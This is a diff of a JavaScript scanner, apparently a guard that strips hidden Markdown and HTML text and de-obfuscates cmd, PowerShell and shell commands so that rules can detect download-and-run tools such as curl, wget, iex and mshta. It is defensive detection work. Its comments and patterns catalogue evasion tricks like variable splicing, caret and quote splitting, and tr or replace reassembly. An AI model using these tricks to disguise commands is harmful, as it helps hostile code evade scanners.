+  if (!/[*~_\\<]|\]\(|[ \t]\n/.test(text)) return text;
+  return withoutTags(text).split(CODE).map((part, i) => (i % 3 === 0 ? part
+    .replace(/\[([^[\]\n]{1,200})\]\((?:https?:|\/|#)[^\s()]{0,400}(?:[ \t]{1,3}"[^"\n]{0,100}")?\)/g, '$1')
+    .replace(/(?<=\S)(?:\*{1,3}|~{1,2})|(?:\*{1,3}|~{1,2})(?=\S)|(?<![\p{L}\p{N}_])_{1,3}(?=[^\s_])|(?<=[^\s_])_{1,3}(?![\p{L}\p{N}_])/gu, '')
+    .replace(/(?:\\|[ \t]{1,20})(?=\n)/g, '').replace(/\\([!-/:-@[-`{-~])/g, '$1') : i % 3 === 1 ? part : '')).join('');
+}
+
+/**
+ * **pass**word: <b>1234</b> without what makes it bold, for the rules that look at words next to an address. The addresses stay as they are,
+ * and so does code.
+ */
+function withoutStyle(text) {
+  if (!/[*_~\\]|<\/?[a-z]/i.test(text)) return text;
+  return withoutTags(text).split(CODE).map((part, i) => (i % 3 === 0 ? part
+    .replace(/https?:\/\/[^\s<>()[\]"'`*~]{1,4000}|(?<=\S)(?:\*{1,3}|~{1,2})|(?:\*{1,3}|~{1,2})(?=\S)|(?<![\p{L}\p{N}_])_{1,3}(?=[^\s_])|(?<=[^\s_])_{1,3}(?![\p{L}\p{N}_])/gu, (x) => (x[0] === 'h' ? x : ''))
     .replace(/\\([!-/:-@[-`{-~])/g, '$1') : i % 3 === 1 ? part : '')).join('');
+}
+
+// An attribute as long as it likes, and the other places on a page that hold words nobody sees
+const ANY_TAG = /<[a-z][a-z0-9-]{0,30}(?=[\s/])(?:[^<>"']|"[^"]{0,20000}"|'[^']{0,20000}'){0,2000}>/gi;
+const UNSEEN_PARTS = [
+  /<\?[\s\S]*?(?:\?>|$)|<!\[CDATA\[[\s\S]*?(?:\]\]>|$)|<![a-z][^>]*>?|<(rp|video)(?:\s[^<>]{0,300})?>[^<]{0,20000}<\/\1>/gi,
+  /!\[[^\]\n]{0,2000}\](?:\((?:[^()\n]|\([^()\n]{0,200}\)){0,4000}\)|\[[^\]\n]{0,300}\])?/g, // the words for an image
+  /\$\$?(?=[^$\n]{0,2000}\\[a-z]*(?:phantom|color|tiny)\b)[^$\n]{1,2000}\$\$?/gi, // formulas can be empty or white
+  /^[ \t>]{0,12}\[(?!\^)[^\]\n]{1,1000}\]:[ \t]{0,20}(?:\n[ \t]{0,20})?\S{1,2000}(?:[ \t]{0,20}\n?[ \t]{0,20}(?:"[^"]{0,2000}"|'[^']{0,2000}'|\([^()]{0,2000}\)))?[ \t]{0,20}$/gm,
+];
+const LINK_TITLE = /(\]\([ \t]{0,9}<?(?:[^\s()<>]|\([^\s()]{0,200}\)){0,2000}>?)[ \t\n]{1,9}(?:"[^"]{0,60000}"|'[^']{0,60000}'|\([^()]{0,60000}\))[ \t]{0,9}\)/g;
+/** Without the long texts that only show when the mouse stands still on a link, or when an image does not load. They keep two words apart. */
+const withoutTitles = (text) => (/\]\([^\n]{100}/.test(text) || /!\[[^\]\n]{100}/.test(text) ? text.split(CODE).map((part, i) => (i % 3 === 0 ? part
+  .replace(LINK_TITLE, (all, link) => (all.length - link.length > 100 ? `${link})` : all)).replace(/!\[[^[\]\n]{100,}\]\([^()\s]{1,4000}(?:[ \t]{1,9}"[^"\n]{0,2000}")?\)/g, ' ') : i % 3 === 1 ? part : '')).join('') : text);
+const FOOTNOTE = /^ {0,3}(\[\^[^\]\s]{1,100}\]):[^\n]*(?:\n(?:[ \t]{2,}[^\n]*|[^\S\n]*(?=\n[ \t]{4})|(?![ \t]*[[#>*+-])[^\n]*\S[^\n]*))*/gm;
+
+/**
+ * Only what a reader has in front of his eyes. A warning or a question makes rsGuard hold back, and one that stands in the title of a
+ * link, in the words for an image or in a footnote that nothing points to has warned nobody.
+ */
+const inSight = (text) => asShown(withoutUnseen(text));
+
+function withoutUnseen(text) {
+  if (!/[<[$]/.test(text)) return text;
+  const named = {};
+  for (const [name] of text.matchAll(/\[\^[^\]\s]{1,100}\]/g)) named[name] = (named[name] ?? 0) + 1;
+  const parts = text.split(CODE).map((part, i) => {
+    if (i % 3) return i % 3 === 1 ? part : '';
+    for (const re of UNSEEN_PARTS) part = part.replace(re, ' ');
+    return part.replace(LINK_TITLE, '$1)').replace(FOOTNOTE, (all, name) => (named[name] > 1 ? all : ' '))
+      .replace(ANY_TAG, (tag) => (tag.length < 300 ? tag : ' '));
+  });
+  return parts.join('');
+}
+
+/** The page before anybody opens a <details>, of which only the summary shows. */
+function withoutFolded(text) {
+  let out = text;
+  for (let i = 0, last; i < 9 && last !== out; i++) { // the inner ones first
+    out = (last = out).replace(/<details(?:(?!\sopen\b)[^<>"']|"[^"]{0,2000}"|'[^']{0,2000}'){0,4000}>((?:(?!<\/?details\b)[\s\S]){0,60000})<\/details>/gi,
+      (_, inside) => `\n${/<summary(?:\s[^<>]{0,300})?>([\s\S]{0,2000}?)<\/summary>/i.exec(inside)?.[1] ?? ''}\n`);
+  }
+  return out;
 }
 
 /**
@@ -807,6 +1068,8 @@ function plainLinks(text) {
     .replace(/\b(https?:)(?:\\\\|\\\/|\/\\)(?=[\w%])/gi, '$1//') // Windows takes these for slashes
     .replace(/(\bhref\s{0,3}=\s{0,3}["']?)(?:\\\\|\\\/|\/\\)(?=[\w%])/gi, '$1https://') // and so does every browser
     .replace(/(\]\(\s{0,3}<?|\bhref\s{0,3}=\s{0,3}["']?|^ {0,3}\[[^\]\n]{1,80}\]:\s{0,3}<?)\/\/(?=[\w%])/gim, '$1https://')
+    // GitHub makes a link of these as well
+    .replace(/(^|[\s*_~(])(?=www\.[\p{L}\p{N}_-]{1,63}\.?[\p{L}\p{N}])/gmu, '$1http://')
     .replace(/\b(https?:\/\/)([^\s\/?#<>()[\]"'`]{0,250}%[2-7][0-9a-f][^\s\/?#<>()[\]"'`]{0,250})/gi, (all, scheme, host) => {
       const plain = host.replace(/%(2[de]|3\d|[46][1-9a-f]|[57][0-9a])/gi, (_, code) => String.fromCharCode(parseInt(code, 16)));
       if (plain === host) return all;
@@ -834,36 +1097,208 @@ function decodeBlobs(text, limit = 120_000) {
     const readable = s.slice(0, 400).replace(/[^\x20-\x7e\n\r\t]/g, '').length / Math.min(400, s.length);
     if (readable > 0.95) { out.push(s); size += s.length; }
   }
+  // bytes.fromhex("63..."), a commit is no text
+  if (/fromhex|unhexlify|["']hex["']|\bpack\s{0,3}\(/i.test(text)) for (const m of text.matchAll(/(?:[0-9a-f]{2}){12,5000}/gi)) {
+    if (size >= limit) break;
+    const s = m[0].replace(/../g, (x) => String.fromCharCode(parseInt(x, 16)));
+    if (!/[^\x20-\x7e\n\r\t]/.test(s)) { out.push(s); size += s.length; }
+  }
   return out;
 }
 
 const STR = `'([^'\\n]{0,400})'|"([^"\\n$]{0,400})"`;
 const joinList = (list, sep) => [...list.matchAll(new RegExp(STR, 'g'))].map((m) => m[1] ?? m[2]).join(sep);
 
-/** 'a'+'b', -join, -f, .Replace(), [char]105, i`ex, p^owershell, $x='..' */
-/** `set a=pow&set b=ershell&!a!!b!` and `!a:~2,4!`, which cmd puts together with /v:on */
+// 'mQshta' -replace 'Q', 'm]]shta'.Replace(']]', '') and ('mQshta' -split 'Q') -join ''
+const [TEXT, PART, NEW] = ['1,400', '1,20', '0,20'].map((n) => `(?:'([^'\\n]{${n}})'|"([^"\\n$]{${n}})")`);
+const SWAP = new RegExp(`${TEXT}\\s{0,3}(?:(\\.)replace\\(|-(c)?i?replace)\\s{0,3}${PART}(?:\\s{0,3},\\s{0,3}${NEW})?(?:\\s{0,3}\\))?`, 'gi');
+const SPLIT = new RegExp(`${TEXT}\\s{0,3}(?:-[ci]?split\\s{0,3}${PART}|\\.split\\(\\s{0,3}${PART}\\s{0,3}\\))\\s{0,3}\\)?\\s{0,3}-join\\s{0,3}(?:''|"")`, 'gi');
+/** The operator takes a pattern and no notice of capitals, the method neither. Only simple patterns, or a post could make this slow. */
+function swap(text, what, by, method, cased) {
+  if (method) return text.split(what).join(by);
+  const source = /^(?:\\[dDsSwW]|\[(?:[a-z\d]-[a-z\d]|[^\]\\^\n-]){1,20}\])\+?$/i.test(what) ? what : what.split(/(?<!\\)\|/).map((x) => x.replace(/\\(?=\W)/g, '').replace(/[\\^$.*+?()[\]{}|/-]/g, '\\$&')).join('|');
+  try { return text.replace(new RegExp(source, cased ? 'g' : 'gi'), () => by); } catch { return text; }
+}
+
+// what cmd puts in for these on nearly every computer, so that %ComSpec:~-7,3% is cmd
+const WINDOWS = Object.entries({ comspec: 'C:\\WINDOWS\\system32\\cmd.exe', systemroot: 'C:\\WINDOWS', windir: 'C:\\WINDOWS', systemdrive: 'C:', programfiles: 'C:\\Program Files', programdata: 'C:\\ProgramData', allusersprofile: 'C:\\ProgramData', public: 'C:\\Users\\Public', os: 'Windows_NT', pathext: '.COM;.EXE;.BAT;.CMD;.VBS;.VBE;.JS;.JSE;.WSF;.WSH;.MSC' });
+const WINDOWS_VALUES = Object.fromEntries(WINDOWS);
+const CMD_USE = '([%!])(\\w{1,30})(?::(?:~(-?\\d{1,3})(?:,(-?\\d{1,3}))?|([^=\\n%!]{1,20})=([^\\n%!]{0,20})))?';
+const CMD_VARIABLE = new RegExp(`(\\bset\\s{1,3}(/p\\s{1,3})?"?(\\w{1,30})=)([^&|"\\n]{0,200})|${CMD_USE}\\5`, 'gi');
+const HAS_VARIABLE = new RegExp(`${CMD_USE}\\1`);
+const CMD_PROGRAM = /^(?:curl|cmd|powershell|pwsh|mshta|msiexec|regsvr32|rundll32|wscript|cscript|certutil|bitsadmin|finger|ssh|pcalua|conhost|forfiles|wmic|start|call)(?:\.exe)?$/i;
+
+/** `set a=pow&set b=ershell&!a!!b!`, %a:~2,4% and %a:x=y%, in the order in which cmd reads them */
 function expandCmd(t) {
-  if (!/![\w:~,-]{1,40}!/.test(t)) return t;
-  const vars = new Map();
-  for (const m of t.matchAll(/\bset\s{1,3}"?(\w{1,20})=([^&|"\n!%]{1,200})/gi)) if (vars.size < 40) vars.set(m[1].toLowerCase(), m[2].trimEnd());
+  if (!HAS_VARIABLE.test(t)) return t;
+  const vars = new Map(WINDOWS);
   let room = FOLD_LIMIT;
-  return t.replace(/!(\w{1,20})(?::~(-?\d{1,3})(?:,(-?\d{1,3}))?)?!/g, (all, name, from, count) => {
-    const v = vars.get(name.toLowerCase());
+  const value = (all, name, from, count, old, by) => {
+    name = name.toLowerCase();
+    let v = vars.get(name);
+    if (from === undefined && old === undefined && v === WINDOWS_VALUES[name]) return name === 'comspec' ? 'cmd.exe' : all;
     if (v === undefined || (room -= v.length) < 0) return all;
+    if (old !== undefined) return v.replace(new RegExp(old.replace(/[^\w\s]/g, '\\$&'), 'gi'), () => by);
     if (from === undefined) return v;
     const start = from < 0 ? Math.max(0, v.length + Number(from)) : Number(from);
     return v.slice(start, count === undefined ? undefined : count < 0 ? Number(count) : start + Number(count));
+  };
+  return t.replace(CMD_VARIABLE, (all, head, asks, name, text, _, ...use) => {
+    if (!head) return value(all, ...use);
+    const v = text.replace(new RegExp(`${CMD_USE}\\1`, 'g'), (x, _sign, ...u) => value(x, ...u));
+    if (asks || !v) vars.delete(name.toLowerCase()); // what set /p reads is not in the text
+    else if (vars.size < MOST_NAMES) vars.set(name.toLowerCase(), v.trimEnd());
+    return head + v;
   });
 }
 
-function unfold(input) {
+/** cu"rl" and cu%nothing%rl are curl to cmd, and so is %i in: for %i in (curl) do %i x.example */
+function shapeCmd(t) {
+  if (!/["%]/.test(t)) return t;
+  return t.replace(/\bfor\s{1,3}(%{1,2}[a-z])\s{1,3}in(?:\s{0,3}\(\s{0,3}([^()\n]{1,8000}?)\s{0,3}\)|\s{0,4}("[^"\n]{1,100}"))\s{0,4}do\s{1,3}([^\n]{1,600})/gi, (all, name, list, one, body) => {
+    let items = one ? [one] : list.split(/[\s,;]+/);
+    // of a long list only the programs, each of them once
+    if (items.length > 5) items = [...new Set(items.map((x) => x.replace(/["^]|\.exe\b/gi, '').toLowerCase()).filter((x) => CMD_PROGRAM.test(x)))];
+    return !items.length || !body.includes(name) ? all : items.map((x) => body.replaceAll(name, () => x.replace(/^"(.*)"$/, '$1'))).join('\n');
+  }).replace(/(?<=\b[a-z]{1,10})%\w{1,20}%(?=[a-z\d]{1,10}\b)/gi, (all, at) => {
+    const word = /[a-z\d]*$/i.exec(t.slice(Math.max(0, at - 12), at))[0] + /^[a-z\d]*/i.exec(t.slice(at + all.length, at + all.length + 12))[0];
+    return CMD_PROGRAM.test(word) ? '' : all;
+  }).replace(/(?<=^|[\s&|(@;'`])(?=[\w.]{0,14}")[\w."]{3,30}(?=[\s<>|&/)]|$)/gm, (all, at) => {
+    const word = all.replaceAll('"', '');
+    if (!CMD_PROGRAM.test(word) || (/^"[^"]*"$/.test(all) && !/(?:^|[\n&|(@'`])\s{0,3}$/.test(t.slice(Math.max(0, at - 4), at)))) return all;
+    return all[0] === '"' && (all.length - word.length) % 2 && !/[|&]\s{0,3}$/.test(t.slice(Math.max(0, at - 4), at)) ? `"${word}` : word;
+  });
+}
+
+const PS_WORD = /\b(?:irm|iwr|iex|invoke-\w|new-object|download(?:string|file|data)|powershell|pwsh|scriptblock|webclient|httpclient|webrequest)/i;
+const PS_ARGS = /\b(irm|iwr|invoke-restmethod|invoke-webrequest)(?=\s)((?:"[^"\n]{0,400}"|'[^'\n]{0,400}'|@\{[^}\n]{0,300}\}|&(?!&)|[^\n;|&"']){1,600})/gi;
+// -Method Get, -Headers @{a='b'}. A value that is worked out on the spot stays where it is.
+const PS_OPTION = /\s-([a-z]{1,40})(?:(?::\s{0,3}|\s{1,5})((?!-[a-z])(?:"(?:[^"\n$]|\$(?!\()){0,400}"|'[^'\n]{0,400}'|@\{[^}\n$(]{0,300}\}|\$\w[\w./\\:-]{0,200}|[^\s"'()@$;|}]{1,300})))?(?=[\s;|)}]|$)/gi;
+const PS_OPERATOR = /^(?:f|[ci]?(?:join|replace|split|match|like|eq|ne|gt|lt|ge|le)|as|is|and|or|not|xor|b(?:and|or|xor|not)|sh[lr])$/i;
+const PS_SWITCH = /^(?:use[bd]\w*|skip\w+|disablek\w*|nop\w*|verb\w*|debug|allow\w+|passt\w*|pres\w+|resume)$/i;
+
+/** Signs that mean the same to PowerShell: & 'irm', .'DownloadString'(...), names from Set-Alias, and options that say nothing about the address. */
+function shapePowerShell(t) {
+  t = t.replace(/<#[^\n]{0,300}?#>/g, ' ').replace(/(?<=[\s)])(?:[\d*]>&1|[\d*]>{1,2}\s{0,3}\$null)(?=[\s;|)}]|$)/gi, ' ')
+    .replace(/(?<=[\w)\]}"']\.|::)(["'])([a-z]{3,30})\1(?=\s{0,3}["'(])/gi, '$2')
+    .replace(/\bmicrosoft\.powershell\.utility\\(?=\w)/gi, '')
+    .replace(/(?<=^|[\s;|&({="'])[&.]\s{0,3}(?:(["'])([a-z]{1,30}(?:-[a-z]{1,30})?)\1|\(\s{0,3}(?:gcm|gal|get-command|get-alias)\s{1,3}["']?([\w-]{1,30})["']?\s{0,3}\))(?=[\s(;|)}]|$)/gim, (_, q, a, b) => a ?? b);
+  const names = new Values();
+  for (const m of t.matchAll(/\b(?:sal|nal|set-alias|new-alias)\s{1,3}(?:-n\w{0,3}\s{1,3})?["']?([\w-]{1,30})["']?\s{1,3}(?:-v\w{0,4}\s{1,3})?["']?(irm|iwr|iex|curl|wget|invoke-(?:restmethod|webrequest|expression))\b/gi)) names.set(m[1].toLowerCase(), m.index, m[2]);
+  if (names.size) t = t.replace(/(?<=(?:^|[;|&({=])\s{0,5})[\w-]{1,30}(?=[\s("';|)}]|$)/gm, (word, at) => names.get(word.toLowerCase(), at) ?? word);
+  // fix'.'example and fix`.example are one word
+  return t.replace(PS_ARGS, (_, name, rest) => name + rest.replace(/`(?=[\w./:?#&-])/g, '').replace(/(?<=\s[\w./:-]{1,80})(["'])([\w./:-]{1,60})\1(?=[\w./:-])/g, '$2').replace(PS_OPTION, (all, flag, value) => {
+    if (PS_OPERATOR.test(flag)) return all;
+    if (/^(?:ur?i?|o(?:u(?:t(?:f\w*)?)?)?)$/i.test(flag)) return ` -${flag} ${value ?? ''}`;
+    return PS_SWITCH.test(flag) && value && !/^\$(?:true|false)$/i.test(value) ? ` ${value}` : ' ';
+  }).replace(/[ \t]{2,}/g, ' '));
+}
+
+const SHELL_WORD = /^(?:curl|wget|(?:ba|z|da|k)?sh|eval|source|sudo|chmod|base64|python3?|perl|osascript|iex|irm|iwr|mshta)$/i;
+const SH = '(?:ba|z|da|k)?sh';
+// Longer ways to say sh <(...), sh -c "...", eval "$(...)", x=$(...) or a | sh. Each pair is the longer one and what it becomes.
+const LONGER = [
+  ['(?<![\\w.-])(?:busybox|exec|command)[ \\t]{1,3}(?=(?:ba|z|da|k)?sh\\b(?!\\s{0,3}[=:(]))', ''],
+  // bash -x <(...) and bash -ec "..."; -n only looks for mistakes
+  [`\\b(${SH})(?:\\s{1,3}(?:[-+](?![a-z]{0,5}[nc]\\b)[a-z]{1,6}|[-+]o\\s{1,3}\\w{1,12}|--(?:login|noprofile|norc|posix|verbose))){1,4}(?=\\s{1,3}(?:-[abe-mo-z]{0,5}c\\s|<<<|[<=]\\(|<\\s{1,3}<\\())`, '$1'],
+  [`\\b(${SH}\\s{1,3})-[abe-mo-z]{1,5}c(?=\\s{1,3}["'$\`])`, '$1-c'],
+  // source /dev/stdin < <(...), bash /dev/fd/3 3< <(...), bash < <(...)
+  [`(?:\\bsource|(?<=^|[\\s;&|({"'\`])\\.|\\b${SH})\\s{1,3}(?:/dev/(?:stdin|fd/\\d{1,2})\\s{0,3})?(?:\\d{0,2}<\\s{1,3}(?=<\\()|(?<=/\\S{5,10}\\s{0,3})(?=<<<))`, 'bash '],
+  ['\\btrap\\s{1,3}(?:--\\s{1,3})?(?=["\'\\\\]{0,6}(?:\\$\\(|`))', 'eval '],
+  ['\\bread\\s{1,3}(?:-(?:\\w{1,4})(?:\\s{1,3}(?:[\'\\\\]{2,8}|""|\\$\'\\\\(?:0|x00)\'|\\d{1,6}))?\\s{1,3}){0,4}(\\w{1,20})\\s{0,3}<\\s{0,3}(?:<\\(|<<\\s{0,3}"?\\$\\()', '$1=$$('],
+  ['\\b(?:mapfile|readarray)\\s{1,3}(?:-\\w{1,3}(?:\\s{1,3}(?:\'\'|""))?\\s{1,3}){0,3}(\\w{1,20})\\s{0,3}<\\s{0,3}<\\(', '$1=$$('],
+  ['\\bprintf\\s{1,3}-v\\s{1,3}(\\w{1,20})\\s{1,3}["\'\\\\]{0,6}%[sb](?:\\\\n)?["\'\\\\]{0,6}\\s{1,3}(?=["\'\\\\]{0,6}\\$\\()', '$1='],
+  // a | xargs -0 sh -c, and the address of a download from a pipe
+  [`\\|\\s{0,3}(?:sudo\\s{1,3})?xargs\\s{1,3}(?:-\\S{1,12}\\s{1,3}(?:['"]\\S{1,3}['"]\\s{1,3})?){0,4}${SH}\\s{1,3}-c(?:\\s{0,3}(["']?)(?:\\{\\}|%|\\$0)\\1(?!\\w)|(?=["'\\\\]|(?:\\s{1,3}[-+]{1,2}\\w{0,4}){0,3}\\s{0,3}(?:$|[\\n;)}&\`#|<>]|\\d[<>])))`, '| sh '],
+  ['\\b(?:echo|printf)\\s{1,3}(["\']?)([\\w:./?=&%-]{4,300})\\1\\s{0,3}\\|\\s{0,3}xargs\\s{1,3}(?:-\\S{1,6}\\s{1,3}){0,3}((?:curl|wget)\\b[^\\n|;&]{0,200})', '$3 $2 '],
+  ['\\bxargs\\s{1,3}(?:-\\S{1,6}\\s{1,3}){0,3}((?:curl|wget)\\b[^\\n|;&<]{0,200})<<<\\s{0,3}(?=["\']?[\\w$])', '$1 '],
+].map(([from, to]) => [new RegExp(from, 'gim'), to]);
+const EACH_LINE = new RegExp(`\\bwhile\\s{1,3}(?:IFS=\\S{0,4}\\s{1,3})?read\\s{1,3}(?:-\\w{1,2}\\s{1,3}){0,3}(\\w{1,20})\\s{0,3}[;\\n]\\s{0,8}do\\s{1,8}(?:eval|${SH}\\s{0,3}(?:-c|<<<))\\s{0,3}[\\\\"']{0,4}\\$\\{?\\1\\}?[\\\\"']{0,4}\\s{0,3}[;\\n]?\\s{0,8}done\\b(?:\\s{0,3}<\\s{0,3}(?=<))?`, 'gi');
+const FUNCTION = /(?:\bfunction\s{1,3}(\w{1,20})\s{0,3}(?:\(\s{0,3}\))?|(?<![\w$.])(\w{1,20})\s{0,3}\(\s{0,3}\))\s{0,3}\{\s{1,8}((?:[^{}]|\$\{[\w@*]{1,20}\}){0,200}\b(?:curl|wget)\b(?:[^{}]|\$\{[\w@*]{1,20}\}){0,300}?)[\s;]{0,8}\}/gi;
+const ALIAS = /\balias\s{1,3}(\w{1,20})=(["']?)((?:\/[\w/]{1,20}\/)?(?:curl|wget|(?:ba|z|da|k)?sh)\b(?:(?<=["'][^"'\n]{0,60})[^"'\n]{0,80})?)\2/gi;
+const WITHOUT = /\b(?:echo|printf)\s{1,3}(?:-\w\s{1,3}|["']?%s(?:\\n)?["']?\s{1,3})?(?:'((?:[^']|'\\''){1,3000})'|"([^"\n$`]{1,3000})")\s{0,3}\|\s{0,3}(?:tr\s{1,3}-d\s{1,3}(["']?)([^\s"'|]{1,30})\3|sed\s{1,3}(?:-e\s{1,3})?(["']?)s([/|#,])([^\n"']{1,20}?)\6([^\n"']{0,20}?)\6g?\5)(?=\s{0,3}[|)`]|\s{0,3}$)/gim;
+const VALUE = /(?<![\w$:-])(\w{1,20})=(?:'((?:[^']|'\\''){1,3000})'|"([^"\n$`]{1,3000})"|([\w.:/-]{1,200})(?=[\s;&)]|$))/g;
+const VALUE_PART = /\$\{(\w{1,20})(?:\/\/\\?([^\s/}]{1,10})(?:\/([^}\n]{0,10}))?|:(\d{1,3})(?::(\d{1,3}))?)\}/g;
+
+const CLASSES = { digit: '0-9', lower: 'a-z', upper: 'A-Z', alpha: 'a-zA-Z', punct: '!-/:-@[-`{-~' };
+/** The text without the signs that tr -d takes out: '~', '0-9' or '[:punct:]' */
+const without = (text, signs) => {
+  const list = signs.replace(/\[:(\w{5}):\]/g, (all, name) => CLASSES[name] ?? all).replace(/\\(?=\W)/g, '');
+  try { return text.replace(new RegExp(`[${list.replace(/[\]\\^]/g, '\\$&')}]`, 'g'), ''); } catch { return text; }
+};
+
+/** Other ways to write what a shell runs, in the form that the rules know. */
+function shorter(t) {
+  if (/[|<]|\btrap\s|\s-\w{0,5}c\s|\bprintf\s{1,3}-v/im.test(t)) {
+    for (const [from, to] of LONGER) t = t.replace(from, to);
+    if (/\bread\s/i.test(t)) t = t.replace(EACH_LINE, 'sh ');
+  }
+  if (/\)\s{0,3}\{|\bfunction\s/i.test(t)) {
+    const count = new Map();
+    for (const [word] of t.matchAll(/\w{1,20}/g)) count.set(word, (count.get(word) ?? 0) + 1);
+    const used = (name) => count.get(name) > 1;
+    const bodies = new Values();
+    for (const m of t.matchAll(FUNCTION)) if (used(m[1] ?? m[2]) && !new RegExp(`\\b${m[1] ?? m[2]}\\b`).test(m[3])) bodies.set(m[1] ?? m[2], m.index, m[3]);
+    if (bodies.size) {
+      const name = `(?:${[...bodies.names.keys()].join('|')})\\b`;
+      t = t.replace(new RegExp(`(\\$\\(|<\\(|\`|(?:^|[;&\\n{]|\\b(?:do|then))\\s{0,3}(?=${name}[^\\n;&]{0,300}[|>]))\\s{0,3}(${name})((?:[ \\t]{1,3}[^\\s;&|<>()\`]{1,300}){0,3})(?=\\s{0,3}(?:[|)\`>]))`, 'g'), (_, before, called, args, at) => {
+        const words = args.trim().split(/\s+/);
+        return before + bodies.get(called, at).replace(/["']?\$(?:\{([1-3@*])\}|([1-3@*]))["']?/g, (_all, x, y) => (/[@*]/.test(x ?? y) ? args : words[(x ?? y) - 1] ?? ''));
+      });
+    }
+  }
+  if (/\balias\s/i.test(t)) {
+    const reals = new Values();
+    for (const m of t.matchAll(ALIAS)) if (!new RegExp(`\\b${m[1]}\\b`, 'i').test(m[3])) reals.set(m[1], m.index, m[3]);
+    t = t.replace(/(?<=(?:^|[;&|\n({`])\s{0,3})\w{1,20}(?=\s|$)/gm, (name, at) => reals.get(name, at) ?? name);
+  }
+  // echo 'cQuQrl' | tr -d Q
+  if (/\|\s{0,3}(?:tr|sed)\s/.test(t)) t = t.replace(WITHOUT, (_, a, b, _q, gone, _r, _s, what, by) => {
+    const text = a?.replaceAll("'\\''", "'") ?? b;
+    return `echo '${gone === undefined ? swap(text, what, by, false, true).slice(0, 3000) : without(text, gone)}'`;
+  });
+  if (/\$\{\w{1,20}(?:\/\/|:\d)/.test(t)) {
+    const vars = new Values();
+    for (const { index, 1: name, 2: a, 3: b, 4: c } of t.matchAll(VALUE)) vars.set(name, index, a?.replaceAll("'\\''", "'") ?? b ?? c);
+    let room = FOLD_LIMIT;
+    t = t.replace(VALUE_PART, (all, name, what, by, from, count, at) => {
+      const v = vars.get(name, at);
+      if (v === undefined || (room -= v.length) < 0) return all;
+      return what === undefined ? v.slice(Number(from), count === undefined ? undefined : Number(from) + Number(count)) : v.split(what).join(by ?? '');
+    });
+  }
+  return t;
+}
+/** What a shell puts together before it looks for a program: 'cu'rl, $(printf cu)rl, and $a$b after a=cu;b=rl */
+function shapeShell(t) {
+  if (/\$\(\s{0,3}(?:echo|printf)\s/.test(t)) t = t.replace(/\$\(\s{0,3}(?:echo|printf)\s{1,3}(["']?)([\w.:/-]{1,60})\1\s{0,3}\)/g, '$2');
+  if (/(?:`|\$\()\s{0,3}(?:echo|printf|which|command|type)\s/.test(t)) t = t.replace(/(?:\\?`|\$\()\s{0,3}(?:echo|printf|which|(?:command|type)\s{1,3}-[vp])\s{1,3}(["']?)((?:\/[\w/]{1,20}\/(?:env\s{1,3})?|env\s{1,3})?([a-z\d]{2,10})(?:\s{1,3}-[a-z]{1,5})?)\1\s{0,3}(?:\\?`|\))/g, (all, _, whole, word) => (SHELL_WORD.test(word) ? whole : all));
+  t = shorter(t);
+  t = t.replace(/(?<![\w"'.\\-])(?=[a-z\d]{0,8}["'])(?:[a-z\d]{1,8}|"[a-z\d]{1,8}"|'[a-z\d]{1,8}'){2,4}(?![\w"'])/gi, (all) => { const word = all.replace(/["']/g, ''); return SHELL_WORD.test(word) ? word : all; });
+  if (!/(?<![\w$])\w{1,20}\+?=["']?[a-z]/i.test(t) || !/\$\{?[a-z_]/i.test(t)) return t;
+  const vars = new Values();
+  for (const m of t.matchAll(/(?<![\w$:-])(\w{1,20})(\+?)=(["']?)([a-z\d]{1,12})\3(?=[\s;&)]|$)/gi)) vars.set(m[1], m.index, m[2] ? `${vars.get(m[1], m.index) ?? ''}${m[4]}`.slice(0, 12) : m[4]);
+  return vars.size ? t.replace(/(?<![\w$\\/.:=-])(?:(?:\$\w{1,20}|\$\{\w{1,20}\}|[a-z\d]{1,8}(?=\$))){1,4}(?:(?<=\})[a-z\d]{1,8})?(?![\w=])/gi, (all, at) => {
+    const word = all.replace(/\$\{?(\w{1,20})\}?/g, (_, name) => vars.get(name, at) ?? '$');
+    return SHELL_WORD.test(word) ? word : all;
+  }) : t;
+}
+
+/** `limit` is where the first piece of a long text ends at the latest. */
+function unfold(input, limit = FOLD_LIMIT) {
   if (input.length > FOLD_LIMIT) {
     // piece by piece, or a long harmless text in front would switch this off
-    const cut = input.lastIndexOf('\n', FOLD_LIMIT);
-    const at = cut > FOLD_LIMIT / 2 ? cut : FOLD_LIMIT;
+    const cut = input.lastIndexOf('\n', limit);
+    const at = cut > limit / 2 ? cut : limit;
     return unfold(input.slice(0, at)) + unfold(input.slice(at));
   }
-  let t = input;
+  let t = input
+    // what a shell reads as a space, {curl,-s,x.example} for the same reason, and curl>a x.example
+    .replace(/\$\{IFS\}|\$IFS(?:\$\d|\b|(?=[a-z]))/g, ' ')
+    .replace(/\{((?:[^\s{},]{0,60}\/)?(?:curl|wget|(?:ba|z)?sh)),([^\s{}]{1,400})\}/gi, (_, a, b) => `${a} ${b.replaceAll(',', ' ')}`)
+    .replace(/\b(curl|wget)(?=\d?[<>])/gi, '$1 ')
+    // c\url and s\h
+    .replace(/(?<![\w\\/.:-])[a-z0-9]{0,8}(?:\\[a-z0-9]{1,8}){1,8}(?![\w\\/.:-])/gi, (all) => { const word = all.replaceAll('\\', ''); return SHELL_WORD.test(word) ? word : all; });
   for (let i = 0; i < 6; i++) {
     const before = t;
     t = t
@@ -882,34 +1317,39 @@ function unfold(input) {
         const parts = [...l.matchAll(new RegExp(STR, 'g'))].map((m) => m[1] ?? m[2]);
         return `'${(a ?? b).replace(/\{(\d)\}/g, (x, n) => parts[n] ?? x)}'`;
       })
-      .replace(/'([^'\n]{1,400})'\s{0,3}(?:\.replace\(\s{0,3}|-c?replace\s{0,3})'([^'\n]{1,20})'\s{0,3},\s{0,3}'([^'\n]{0,20})'\)?/gi, (_, s, a, b) => `'${s.split(a).join(b).slice(0, 400)}'`)
-      // 'm]]s]]hta' -replace ']' takes the sign out
-      .replace(/'([^'\n]{1,400})'\s{0,3}-c?replace\s{0,3}'(\\?[^'\n\w])\2{0,3}'(?!\s{0,3},)/gi, (_, s, a) => `'${s.split(a.slice(-1)).join('')}'`)
+      .replace(SWAP, (_, a, b, method, cased, c, d, e, f) => `'${swap(a ?? b, c ?? d, e ?? f ?? '', method, cased).slice(0, 400)}'`)
+      .replace(SPLIT, (_, a, b, c, d, e, f) => `'${(c === undefined && d === undefined ? (a ?? b).split(e ?? f) : swap(a ?? b, c ?? d, '\0').split('\0')).join('')}'`)
